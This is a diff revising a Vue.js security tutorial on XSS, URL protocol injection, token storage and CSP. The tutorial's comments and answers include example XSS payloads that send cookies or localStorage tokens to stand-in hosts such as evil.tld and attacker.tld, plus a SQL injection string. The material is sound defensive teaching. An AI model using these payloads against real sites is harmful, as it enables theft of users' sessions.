@@ -7,14 +7,16 @@ tags: ["security"]
 
 # 22 — Security
 
+Vue protects your DOM by default: template interpolations (`{{ text }}`) create literal DOM text nodes, and attribute bindings (`:title="bio"`) assign properties directly so HTML tags in user input are displayed harmlessly rather than executed. Security breaches in Vue apps almost always happen at the **three escape hatches** where developers step around the framework: injecting raw strings via `v-html`, binding unvalidated URLs into `:href`, or storing sensitive tokens in `localStorage` where a single third-party script vulnerability can exfiltrate them. A pro closes all three doors with reactive sanitization, protocol allowlists, `HttpOnly` session cookies, and strict Content Security Policy (CSP) headers.
+
 **Practice goal** · Display markup characters without interpreting them.
 
 ## Quick prediction
 
 What happens in this Vue example?
 
-::code-wrapper{language="vue"}
-```vue
+::code-wrapper{language="html"}
+```html
 <p>{{ comment }}</p>
 ```
 ::
@@ -22,322 +24,151 @@ What happens in this Vue example?
 <details>
 <summary>Check your reasoning</summary>
 
-Renders markup as text. Avoid v-html for untrusted comments.
+Even if `comment` is `<img src=x onerror=alert(1)>`, Vue sets `textContent` on the `<p>` node, rendering the literal characters safely on screen without parsing HTML or firing `onerror`. Never switch to `v-html` for plain user text.
 
 </details>
 
-## XSS Prevention — Auto-Escaping vs v-html
+## XSS — Auto-Escaping vs `v-html` Sanitization
 
-::code-wrapper{language="vue" filename="XSSPrevention.vue"}
-```vue
-<script setup>
-import { ref, computed } from 'vue'
-import DOMPurify from 'dompurify'
+| Binding Syntax | What Vue Does Under the Hood | Safe for Untrusted User Input? |
+|---|---|---|
+| `{{ userText }}` | Sets `Node.textContent` (never parsed as HTML) | **Yes** |
+| `:alt="userText"` | Sets attribute/DOM property value | **Yes** (except URL attributes like `:href` / `:src`!) |
+| `v-html="rawHtml"` | Assigns directly to `Element.innerHTML` | **No — immediate XSS vector** unless sanitized |
 
-const userComment = ref('<script>alert("xss")<\/script>')
-const userBio = ref('<img src=x onerror=alert(1)>')
-const trustedHtml = ref('<strong>Bold text</strong>')
-</script>
+❌ **Naive `v-html` on user markdown or comments (executes arbitrary JS)**:
 
-<template>
-  <!-- ── SAFE: {{ }} escapes all HTML entities ── -->
-  <!-- Renders literally: <script>alert("xss")</script> as text, not executed -->
-  <p>{{ userComment }}</p>
-
-  <!-- ── SAFE: v-bind escapes attribute values ── -->
-  <img :alt="userBio" />  <!-- onerror in alt text, not as an attribute -->
-
-  <!-- ── DANGEROUS: v-html injects raw HTML — XSS vector ── -->
-  <!-- <p v-html="userComment" /> → <script> executes! -->
-  <!-- NEVER use v-html with user-generated content without sanitization. -->
-
-  <!-- ── SAFE: sanitize with DOMPurify before v-html ── -->
-  <p v-html="DOMPurify.sanitize(trustedHtml)" />
-  <!-- DOMPurify removes: <script>, onerror, onclick, javascript: URLs -->
-  <!-- Keeps: <strong>, <em>, <a href>, <p>, <br>, safe tags only -->
-</template>
+::code-wrapper{language="html"}
+```html
+<!-- ❌ If comment contains <img src=x onerror="fetch('https://evil.tld/?c='+document.cookie)">, JS runs! -->
+<div v-html="comment" />
 ```
 ::
 
-### Anti-Pattern: v-html with User Content
+✅ **Pro fix — reactive `computed` sanitization with `DOMPurify`**:
 
-::code-wrapper{language="vue" filename="XSSBug.vue"}
-```vue
-<script setup>
-import { ref } from 'vue'
-const comment = ref('')  // user input
-</script>
-
-<template>
-  <!-- ❌ WRONG: direct v-html on user input — XSS vulnerability -->
-  <div v-html="comment" />
-  <!-- User types: <img src=x onerror="fetch('https://evil.com?cookie='+document.cookie)" /> -->
-  <!-- The onerror handler runs, stealing the user's cookies. -->
-</template>
-```
-::
-
-::code-wrapper{language="vue" filename="XSSFixed.vue"}
-```vue
-<script setup>
-import { ref, computed } from 'vue'
+::code-wrapper{language="html" filename="SafeComment.vue"}
+```html
+<script setup lang="ts">
+import { computed } from 'vue'
 import DOMPurify from 'dompurify'
 
-const comment = ref('')
-
-// ── Sanitized HTML: computed re-runs when comment changes ──
-const safeHtml = computed(() => DOMPurify.sanitize(comment.value))
+const { rawHtml } = defineProps<{ rawHtml: string }>()
+const safeHtml = computed(() =>
+  DOMPurify.sanitize(rawHtml, {
+    ALLOWED_TAGS: ['p', 'br', 'strong', 'em', 'code', 'pre', 'ul', 'li', 'a'],
+    ALLOWED_ATTR: ['href'],
+  })
+)
 </script>
-
 <template>
-  <!-- ✅ CORRECT: sanitized before v-html -->
   <div v-html="safeHtml" />
 </template>
 ```
 ::
 
-## DOMPurify Configuration — Custom Allowed Tags
+Wrapping `DOMPurify.sanitize` inside `computed()` guarantees every reactive prop change is scrubbed before touching `innerHTML`, stripping `<script>`, `onerror`, `<svg onload>`, and `javascript:` URIs.
 
-::code-wrapper{language="typescript" filename="sanitization.ts"}
-```typescript
-import DOMPurify from 'dompurify'
+## The Hidden XSS Vector — `:href` & `:src` Protocol Injection
 
-// ── Custom DOMPurify config: allow specific tags and attributes ──
-const cleanHtml = DOMPurify.sanitize(userInput, {
-  ALLOWED_TAGS: ['p', 'br', 'strong', 'em', 'a', 'ul', 'ol', 'li', 'code', 'pre'],
-  ALLOWED_ATTR: ['href', 'class'],
-  // ── FORBID_ATTR: explicitly block dangerous attributes ──
-  FORBID_ATTR: ['style', 'onerror', 'onclick', 'onload'],
-  // ── ALLOW_DATA_ATTR: allow data-* attributes (custom) ──
-  ALLOW_DATA_ATTR: false,
-  // ── ALLOWED_URI_REGEXP: restrict URI schemes ──
-  // Only allow http, https, mailto — block javascript:, data:, etc.
-  ALLOWED_URI_REGEXP: /^(?:(?:https?|mailto):)/i,
-})
+Beginners assume `:href="userProfile.website"` is safe because Vue escapes HTML quotes. Escaping quotes does **not** stop `javascript:` URLs! If `website` is `"javascript:alert(document.cookie)"`, clicking the `<a>` tag executes the attacker's JavaScript inside your origin.
 
-// ── Hook: inspect and modify elements after sanitization ──
-DOMPurify.addHook('afterSanitizeAttributes', (node) => {
-  // Force all links to open in new tab with rel="noopener noreferrer"
-  if (node.tagName === 'A' && node.getAttribute('href')) {
-    node.setAttribute('target', '_blank')
-    node.setAttribute('rel', 'noopener noreferrer')
-  }
-})
+❌ **Naive dynamic link binding**:
 
-// ── Content Security Policy (CSP) nonce: add to allowed scripts ──
-DOMPurify.addHook('afterSanitizeAttributes', (node) => {
-  if (node.tagName === 'SCRIPT') {
-    node.setAttribute('nonce', cspNonce)  // aligns with CSP header
-  }
-})
+::code-wrapper{language="html"}
+```html
+<a :href="user.websiteUrl">Visit Website</a>
 ```
 ::
 
-## Credential Handling — Token Storage Strategy
+✅ **Pro fix — parse and enforce an explicit `http:` / `https:` protocol allowlist**:
 
-::code-wrapper{language="typescript" filename="credential-security.ts"}
+::code-wrapper{language="typescript" filename="safeUrl.ts"}
 ```typescript
-import { ref, readonly, type Ref } from 'vue'
+export function toSafeUrl(raw: string): string {
+  try {
+    const parsed = new URL(raw, window.location.origin)
+    return ['http:', 'https:', 'mailto:'].includes(parsed.protocol) ? parsed.href : '#'
+  } catch {
+    return '#'
+  }
+}
+```
+::
 
-// ── Token storage: localStorage vs httpOnly cookie ──
-// localStorage: accessible to JS (XSS can steal it).
-// httpOnly cookie: NOT accessible to JS (immune to XSS), sent automatically.
+Always pair external links with `target="_blank" rel="noopener noreferrer"` so opened tabs cannot hijack `window.opener`.
 
-// ── Production pattern: short-lived access token in memory + refresh in httpOnly cookie ──
+## Credential Storage — Memory + `HttpOnly` Cookies
+
+| Storage Location | Survives Tab Refresh? | Readable by XSS JS? | Sent on Cross-Site Requests (CSRF)? |
+|---|---|---|---|
+| `localStorage` / `sessionStorage` | Yes | **Yes (`localStorage.getItem`)** | No |
+| JS-readable Cookie | Yes | **Yes (`document.cookie`)** | Depends on `SameSite` |
+| **`HttpOnly; Secure; SameSite=Lax` Cookie** | **Yes** | **No — invisible to JS** | Protected on state-changing `POST` |
+| **In-Memory Vue `ref()`** | No (rehydrated via silent refresh) | Harder to dump globally | No |
+
+Keep long-lived refresh tokens strictly in `HttpOnly; Secure; SameSite=Strict` cookies managed by your backend, and hold short-lived access tokens only in an unexported in-memory `ref`:
+
+::code-wrapper{language="typescript" filename="useAuth.ts"}
+```typescript
+const accessToken = ref<string | null>(null) // memory-only — never touches localStorage!
+
 export function useAuth() {
-  // ── Access token: in memory only — lost on refresh, but immune to XSS theft ──
-  const accessToken = ref<string | null>(null)
-
-  // ── Refresh token: httpOnly cookie set by server, never touched by JS ──
-  // Server sets Set-Cookie: refresh_token=...; HttpOnly; Secure; SameSite=Strict
-
-  async function login(credentials: { email: string; password: string }) {
-    const res = await fetch('/api/auth/login', {
-      method: 'POST',
-      body: JSON.stringify(credentials),
-      credentials: 'include',  // send/receive cookies (refresh token)
-    })
-
-    const data = await res.json()
-    accessToken.value = data.accessToken  // in memory only
-    // Refresh token is in httpOnly cookie — never in JS.
+  async function refreshSession() {
+    const res = await fetch('/api/auth/refresh', { method: 'POST', credentials: 'include' })
+    accessToken.value = res.ok ? (await res.json()).accessToken : null
   }
-
-  async function refresh() {
-    // ── Refresh: server reads httpOnly cookie, returns new access token ──
-    const res = await fetch('/api/auth/refresh', {
-      credentials: 'include',  // sends the httpOnly refresh cookie
-    })
-
-    if (!res.ok) {
-      accessToken.value = null  // refresh failed — must re-login
-      throw new Error('Session expired')
-    }
-
-    const data = await res.json()
-    accessToken.value = data.accessToken
-  }
-
-  function logout() {
-    accessToken.value = null
-    // Server endpoint clears the httpOnly cookie (can't clear it from JS).
-    fetch('/api/auth/logout', { method: 'POST', credentials: 'include' })
-  }
-
-  return {
-    accessToken: readonly(accessToken),  // read-only — no external mutation
-    login,
-    refresh,
-    logout,
-  }
+  return { accessToken: readonly(accessToken), refreshSession }
 }
 ```
 ::
 
-## Content Security Policy (CSP)
+## Content Security Policy (CSP) & Vue Builds
 
-::code-wrapper{language="typescript" filename="csp-config.ts"}
+A strong HTTP `Content-Security-Policy` header blocks inline scripts and unauthorized data exfiltration even if an XSS bug slips through:
+
+::code-wrapper{language="typescript" filename="cspHeader.ts"}
 ```typescript
-// ── CSP header: restricts where resources can load from ──
-// Prevents XSS even if v-html is compromised — scripts can't execute
-// unless their source is in the CSP allowlist.
-
-// ── Express (or any backend): set CSP header ──
-const cspHeader = [
-  "default-src 'self'",                    // everything from same origin only
-  "script-src 'self'",                     // scripts from same origin only (no inline)
-  // For Vue: avoid inline scripts. Vite bundles all JS into external files.
-  // If using eval (rare): add 'unsafe-eval' (NOT recommended for production).
-
-  "style-src 'self' 'unsafe-inline'",     // styles: same origin + inline (scoped CSS)
-  // Vue scoped CSS uses inline <style> → 'unsafe-inline' required for styles.
-
-  "img-src 'self' data: https:",          // images: same origin, data URIs, HTTPS
-  "font-src 'self' https://fonts.gstatic.com",  // fonts from Google Fonts
-  "connect-src 'self' https://api.example.com",  // XHR/fetch to API only
-  "frame-ancestors 'none'",               // prevent clickjacking (no iframes)
-  "base-uri 'self'",                      // prevent <base> injection
-  "form-action 'self'",                   // forms submit to same origin only
+export const CSP_HEADER = [
+  "default-src 'self'",
+  "script-src 'self'",                // blocks inline <script> & eval(); works with precompiled SFCs!
+  "style-src 'self' 'unsafe-inline'", // needed if components use runtime CSS v-bind() or transitions
+  "connect-src 'self' https://api.example.com",
+  "frame-ancestors 'none'",           // blocks clickjacking iframes
+  "base-uri 'self'",
 ].join('; ')
-
-// ── Vite: inject nonce for inline scripts (if needed) ──
-// vite.config.ts:
-// build: {
-//   rollupOptions: {
-//     output: {
-//       // Vite's module preload polyfill uses inline scripts → need nonce
-//     }
-//   }
-// }
 ```
 ::
 
-## SQL Injection — API Boundary
-
-::code-wrapper{language="typescript" filename="api-security.ts"}
-```typescript
-// ── Vue itself doesn't talk to the database — but your API does ──
-// Security boundary: validate ALL input on the server, never trust client state.
-
-// ── Anti-pattern: building SQL from user input ──
-// ❌ const query = `SELECT * FROM users WHERE name = '${userName.value}'`
-// User types: ' OR '1'='1 → returns all users (SQL injection)
-
-// ── Correct: parameterized queries ──
-// Server (example with better-sqlite3):
-// const stmt = db.prepare('SELECT * FROM users WHERE name = ?')
-// const result = stmt.get(userName)  // parameterized — injection-safe
-
-// ── Vue-side: send data, don't build queries ──
-async function searchUsers(name: string) {
-  const res = await fetch('/api/users/search', {
-    method: 'POST',
-    body: JSON.stringify({ name }),  // server validates + parameterizes
-  })
-  return res.json()
-}
-
-// ── Validate on client (UX) AND server (security) ──
-// Client validation: fast feedback, reduces server load.
-// Server validation: security boundary — never trust client-side validation alone.
-function validateEmail(email: string): boolean {
-  return /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email)
-}
-```
-::
+Notice `script-src 'self'` without `'unsafe-eval'`: precompiled `.vue` Single-File Components compile templates into standard JS render functions at build time (`vue.runtime.esm-bundler.js`), so production Vue never calls `new Function()` or `eval()`!
 
 ## 💡 Tips & Tricks
 
-::code-wrapper{language="typescript" filename="tips.ts"}
-```typescript
-// ── 1. {{ }} and v-bind escape by default — you're safe by default ──
-// Only v-html opts out. Audit every v-html usage in your codebase.
-
-// ── 2. Sanitize markdown before rendering ──
-import DOMPurify from 'dompurify'
-import { marked } from 'marked'
-const safeHtml = DOMPurify.sanitize(marked.parse(userMarkdown))
-// marked converts markdown → HTML, DOMPurify strips any XSS in the HTML.
-
-// ── 3. Use rel="noopener noreferrer" on target="_blank" links ──
-// <a href="..." target="_blank" rel="noopener noreferrer">
-// Prevents the new tab from accessing window.opener (reverse tabnabbing).
-
-// ── 4. SameSite cookie attribute for CSRF prevention ──
-// Set-Cookie: token=...; SameSite=Strict; Secure; HttpOnly
-// SameSite=Strict: cookie not sent on cross-site requests (CSRF-safe).
-
-// ── 5. Don't store secrets in .env without VITE_ prefix ──
-// Non-VITE_ vars stay server-side. VITE_ vars are in the bundle (public).
-// Never put API secrets in VITE_ variables — they're in client JS.
-```
-::
+- **Safety (Never Compile Untrusted Templates)**: Never concatenate user input into runtime Vue `template: '...'` strings using the full build (`vue.esm-bundler.js`)—server/client template injection equals full Remote Code Execution in the user's browser.
+- **Safety (Client Validation ≠ Security)**: Form validation in Vue (`v-model` regexes, Zod schemas, `:disabled` buttons) exists purely for fast UX—anyone with `curl` bypasses your UI completely, so enforce authorization and parameterized SQL/ORM queries on the server.
+- **Idiom (DOMPurify Link Hook)**: Register a one-time `DOMPurify.addHook('afterSanitizeAttributes', ...)` at app boot to automatically stamp `rel="noopener noreferrer"` onto every sanitized `<a>` tag.
+- **Operations (Secrets Audit)**: Audit `.env` files in CI to verify no private API key starts with `VITE_` or `NUXT_PUBLIC_`—anything with those prefixes ships verbatim inside public browser chunks.
 
 ## ⚠️ Edge Cases & Gotchas
 
-::code-wrapper{language="typescript" filename="edge-cases.ts"}
-```typescript
-// ── 1. v-html with computed sanitization is NOT reactive-safe ──
-// If you sanitize once and store the result, later changes to the input
-// don't re-sanitize. Use a computed that sanitizes on every change.
+- **Gotcha (SSR `DOMPurify` Crash)**: Browser `dompurify` requires `window.document` and throws `TypeError: dompurify.sanitize is not a function` during Node/Nuxt SSR. Use `isomorphic-dompurify` (or sanitize on the server API before storing/returning HTML).
+- **Gotcha (Markdown Parser HTML Pass-Through)**: Libraries like `marked` and `markdown-it` pass raw inline `<script>` and `<img onerror>` tags straight through into their HTML output! Always pipe `DOMPurify.sanitize(marked.parse(md))`, never `marked.parse(md)` alone.
+- **Gotcha (`v-bind="userObject"` Attribute Clobbering)**: Spreading an untrusted JSON object onto an element via `v-bind="payload"` lets an attacker overwrite `:href`, `:src`, `id`, or `class` attributes arbitrarily. Destructure only explicit expected props.
+- **Gotcha (SVG Upload XSS)**: Allowing users to upload `.svg` avatars and serving them from your own domain (`<a href="/uploads/avatar.svg">`) executes `<script>` tags embedded inside the SVG XML when opened directly! Serve user uploads from an isolated `Content-Disposition: attachment` or sandboxed CDN domain.
 
-// ── 2. DOMPurify doesn't sanitize CSS ──
-// <style> tags and style attributes can contain CSS-based attacks
-// (expression(), url(javascript:...)). DOMPurify strips <style> by default.
+## 🔍 Spot the Bug
 
-// ── 3. localStorage is readable by any script on the page ──
-// If XSS succeeds, the attacker reads localStorage.getItem('token').
-// Use httpOnly cookies for sensitive tokens, not localStorage.
+The developer escaped `<script>` tags by avoiding `v-html` and using standard Vue bindings, yet a security audit still flags a High-Severity Stored XSS vulnerability here. Where is it?
 
-// ── 4. Template expressions are sandboxed — limited globals ──
-// {{ window.location }} → undefined. Only safe globals (Math, Date, etc.)
-// This prevents some XSS via template injection, but doesn't replace v-html care.
-
-// ── 5. CSP 'unsafe-inline' for styles is required for Vue scoped CSS ──
-// Vue injects <style> tags at runtime in dev mode → CSP needs 'unsafe-inline' for styles.
-// In production (build mode): styles are external files → can remove 'unsafe-inline'.
-
-// ── 6. href="javascript:..." in user-provided links ──
-// <a :href="userUrl"> — if userUrl is "javascript:alert(1)", clicking runs the script.
-// Validate: if (!userUrl.startsWith('http')) userUrl = '#'  // force safe protocol
-```
-::
-
-## 🧠 Spot the Bug
-
-A comment section renders user input via `v-html` and a user injects a cookie-stealing script.
-
-::code-wrapper{language="vue" filename="SecurityBug.vue"}
-```vue
-<script setup>
-import { ref } from 'vue'
-const comment = ref('')
+::code-wrapper{language="html" filename="AuthorBio.vue"}
+```html
+<script setup lang="ts">
+defineProps<{ name: string; bio: string; portfolioUrl: string }>()
 </script>
-
 <template>
-  <input v-model="comment" placeholder="Write a comment" />
-  <!-- ❌ v-html on raw user input — XSS vulnerability -->
-  <div v-html="comment" />
+  <h3>{{ name }}</h3>
+  <p>{{ bio }}</p>
+  <a :href="portfolioUrl">View Portfolio</a>
 </template>
 ```
 ::
@@ -345,30 +176,16 @@ const comment = ref('')
 <details>
 <summary>Answer</summary>
 
-`v-html` injects the user's input as raw HTML. A malicious user can type `<img src=x onerror="fetch('https://evil.com?c='+document.cookie)">` — the `onerror` handler executes when the image fails to load, stealing cookies.
+`:href="portfolioUrl"` binds an unvalidated user string directly to an anchor's `href`. If a user saves `portfolioUrl` as `"javascript:fetch('https://attacker.tld/?t='+localStorage.token)"`, Vue renders that string into the `href` attribute and clicking **View Portfolio** executes the attacker's payload!
 
-**Fix** — sanitize with DOMPurify before `v-html`:
+Validate the URL protocol through `new URL()` so only `http:` and `https:` schemes render:
 
-::code-wrapper{language="vue" filename="SecurityFixed.vue"}
-```vue
-<script setup>
-import { ref, computed } from 'vue'
-import DOMPurify from 'dompurify'
-
-const comment = ref('')
-
-// Sanitize on every change — removes script tags, onerror, onclick, etc.
-const safeComment = computed(() => DOMPurify.sanitize(comment.value))
-</script>
-
-<template>
-  <input v-model="comment" placeholder="Write a comment" />
-  <!-- ✅ Sanitized HTML — dangerous tags/attrs stripped -->
-  <div v-html="safeComment" />
-</template>
+::code-wrapper{language="html"}
+```html
+<a :href="/^https?:\/\//i.test(portfolioUrl) ? portfolioUrl : '#'" rel="noopener noreferrer">
+  View Portfolio
+</a>
 ```
 ::
-
-**The lesson**: `v-html` bypasses Vue's auto-escaping. Always sanitize user-generated content with DOMPurify (or equivalent) before passing it to `v-html`. The default `{{ }}` interpolation escapes everything — use it unless you specifically need raw HTML.
 
 </details>
